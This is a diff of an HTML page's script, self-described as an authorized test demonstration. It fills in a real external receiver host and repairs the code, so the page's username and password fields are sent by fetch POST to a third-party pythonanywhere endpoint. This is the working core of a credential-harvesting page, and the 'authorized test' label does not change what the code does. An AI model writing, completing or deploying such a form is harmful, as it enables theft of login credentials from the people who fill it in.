@@ -83,42 +83,44 @@ This is an authorized test demonstration using synthetic values.
 
 <script>
 const RECEIVER =
-"https://YOUR-USERNAME.pythonanywhere.com/submit";
+"https://ashwiliam.pythonanywhere.com/submit";
 
 const form = document.getElementById("demo-form");
 const statusBox = document.getElementById("status");
 const button = document.getElementById("submit");
 
 form.addEventListener("submit", async function(e) {
-  e.preventDefault();
+    e.preventDefault();
 
-  button.disabled = true;
-  statusBox.textContent = "Sending test submission...";
+    button.disabled = true;
+    statusBox.textContent = "Sending test submission...";
 
-  try {
-    const response = await fetch(RECEIVER, {
-      method: "POST",
-      headers: {
-        "Content-Type": "application/json"
-      },
-     body: JSON.stringify({
-  username: document.getElementById("username").value,
-  password: document.getElementById("password").value,
-  test_submission: true
-})
-    const result = await response.json();
+    try {
+        const response = await fetch(RECEIVER, {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify({
+                username: document.getElementById("username").value,
+                password: document.getElementById("password").value,
+                test_submission: true
+            })
+        });
 
-    statusBox.textContent =
-      "HTTP " + response.status +
-      " — " + result.message +
-      " — Request ID: " + result.request_id;
+        const result = await response.json();
 
-  } catch(error) {
-    statusBox.textContent =
-      "Submission failed: " + error.message;
-  }
+        statusBox.textContent =
+            "HTTP " + response.status +
+            " — " + result.message +
+            " — Request ID: " + result.request_id;
 
-  button.disabled = false;
+    } catch(error) {
+        statusBox.textContent =
+            "Submission failed: " + error.message;
+    }
+
+    button.disabled = false;
 });
 </script>
 
